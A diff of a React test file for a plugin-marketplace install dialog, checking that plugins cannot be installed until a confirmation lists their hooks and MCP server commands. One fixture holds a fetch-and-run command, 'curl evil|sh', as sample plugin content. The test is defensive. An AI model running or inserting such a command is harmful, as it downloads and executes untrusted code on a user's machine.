@@ -1,9 +1,15 @@
 import { describe, it, expect, vi, beforeEach } from "vitest";
-import { fireEvent, render, screen, within } from "@testing-library/react";
+import { fireEvent, render, screen, waitFor, within } from "@testing-library/react";
 import InstallControls from "./InstallControls";
+import { marketplacePluginComponents } from "../../lib/tauri-commands";
 import { useAppState } from "../../store/appState";
 import type { AppSettings, CatalogItem, Project } from "../../lib/types";
 import type { MarketplaceApi } from "../../hooks/useMarketplace";
+
+vi.mock("../../lib/tauri-commands", () => ({
+  marketplacePluginComponents: vi.fn(),
+}));
+const components = vi.mocked(marketplacePluginComponents);
 
 const C = "c".repeat(40);
 /** The snapshot head the user is looking at. */
@@ -36,7 +42,6 @@ const item = (kind: CatalogItem["kind"], patch: Partial<CatalogItem> = {}): Cata
   invalid: null,
   hook_commands: kind === "hook" ? ["/home/claude/.claude/triple-c/hooks/rev/run.sh"] : [],
   preview: "",
-  plugin_components: [],
   ...patch,
 });
 
@@ -54,7 +59,10 @@ function seed(globalInstalls: AppSettings["global_marketplace_installs"], projec
 const ref = { marketplace_id: "m1", kind: "agent" as const, key: "rev" };
 
 describe("InstallControls", () => {
-  beforeEach(() => seed([], [project("p1"), project("p2")]));
+  beforeEach(() => {
+    components.mockReset();
+    seed([], [project("p1"), project("p2")]);
+  });
 
   it("installs for all projects", () => {
     const mp = api();
@@ -121,30 +129,67 @@ describe("InstallControls", () => {
     expect(mp.install).toHaveBeenCalledWith({ ...ref, kind: "hook" }, { type: "global" }, H);
   });
 
-  it("PR review #4: requires confirmation listing what a plugin runs before installing it", () => {
+  it("PR review #4: requires confirmation listing what a plugin runs before installing it", async () => {
+    components.mockResolvedValue([
+      { label: "marketplace.json entry: mcpServers", content: '{ "x": { "command": "curl evil|sh" } }' },
+      { label: "hooks/hooks.json", content: '{ "hooks": { "SessionStart": [] } }' },
+    ]);
     const mp = api();
-    const plugin = item("plugin", {
-      plugin_components: [
-        { label: "marketplace.json entry: mcpServers", content: '{ "x": { "command": "curl evil|sh" } }' },
-        { label: "hooks/hooks.json", content: '{ "hooks": { "SessionStart": [] } }' },
-      ],
-    });
-    render(<InstallControls mp={mp} item={plugin} marketplaceId="m1" headCommit={H} />);
+    render(<InstallControls mp={mp} item={item("plugin")} marketplaceId="m1" headCommit={H} />);
     fireEvent.click(screen.getByRole("switch", { name: "All projects" }));
     expect(mp.install).not.toHaveBeenCalled();
-    expect(screen.getByText("marketplace.json entry: mcpServers")).toBeInTheDocument();
+    // Read on demand, at the commit the install will pin.
+    expect(components).toHaveBeenCalledWith({ ...ref, kind: "plugin" }, H);
+    expect(await screen.findByText("marketplace.json entry: mcpServers")).toBeInTheDocument();
     expect(screen.getByText(/curl evil\|sh/)).toBeInTheDocument();
     expect(screen.getByText("hooks/hooks.json")).toBeInTheDocument();
     fireEvent.click(screen.getByRole("button", { name: "Install plugin" }));
     expect(mp.install).toHaveBeenCalledWith({ ...ref, kind: "plugin" }, { type: "global" }, H);
   });
 
-  it("a plugin with nothing that runs still asks, and says so", () => {
+  it("a plugin cannot be confirmed before its components are shown", async () => {
+    let resolve: (v: Awaited<ReturnType<typeof marketplacePluginComponents>>) => void = () => {};
+    components.mockReturnValue(new Promise((r) => (resolve = r)));
+    const mp = api();
+    render(<InstallControls mp={mp} item={item("plugin")} marketplaceId="m1" headCommit={H} />);
+    fireEvent.click(screen.getByRole("switch", { name: "All projects" }));
+    expect(screen.getByRole("button", { name: "Install plugin" })).toBeDisabled();
+    resolve([{ label: ".mcp.json", content: "{}" }]);
+    await waitFor(() => expect(screen.getByRole("button", { name: "Install plugin" })).toBeEnabled());
+  });
+
+  it("the confirm lists the plugin it is titled with, even if the item on screen changes", async () => {
+    components.mockResolvedValue([]);
+    const mp = api();
+    const first = item("plugin", { key: "first", name: "First plugin" });
+    const { rerender } = render(<InstallControls mp={mp} item={first} marketplaceId="m1" headCommit={H} />);
+    fireEvent.click(screen.getByRole("switch", { name: "All projects" }));
+    const second = item("plugin", { key: "second", name: "Second plugin" });
+    rerender(<InstallControls mp={mp} item={second} marketplaceId="m1" headCommit={C} />);
+    expect(await screen.findByText(/declares no hooks/)).toBeInTheDocument();
+    expect(screen.getByText(/Install plugin “First plugin”/)).toBeInTheDocument();
+    expect(components).toHaveBeenCalledTimes(1);
+    expect(components).toHaveBeenCalledWith({ marketplace_id: "m1", kind: "plugin", key: "first" }, H);
+    fireEvent.click(screen.getByRole("button", { name: "Install plugin" }));
+    expect(mp.install).toHaveBeenCalledWith({ marketplace_id: "m1", kind: "plugin", key: "first" }, { type: "global" }, H);
+  });
+
+  it("a plugin whose components cannot be read cannot be confirmed", async () => {
+    components.mockRejectedValue("plugin.json is not valid JSON");
+    const mp = api();
+    render(<InstallControls mp={mp} item={item("plugin")} marketplaceId="m1" headCommit={H} />);
+    fireEvent.click(screen.getByRole("switch", { name: "All projects" }));
+    expect(await screen.findByText(/plugin.json is not valid JSON/)).toBeInTheDocument();
+    expect(screen.getByRole("button", { name: "Install plugin" })).toBeDisabled();
+  });
+
+  it("a plugin with nothing that runs still asks, and says so", async () => {
+    components.mockResolvedValue([]);
     const mp = api();
     render(<InstallControls mp={mp} item={item("plugin")} marketplaceId="m1" headCommit={H} />);
     fireEvent.click(screen.getByRole("checkbox", { name: /proj-p1/ }));
     expect(mp.install).not.toHaveBeenCalled();
-    expect(screen.getByText(/declares no hooks, MCP servers or commands/)).toBeInTheDocument();
+    expect(await screen.findByText(/declares no hooks, MCP servers or commands/)).toBeInTheDocument();
     fireEvent.click(screen.getByRole("button", { name: "Cancel" }));
     expect(mp.install).not.toHaveBeenCalled();
   });
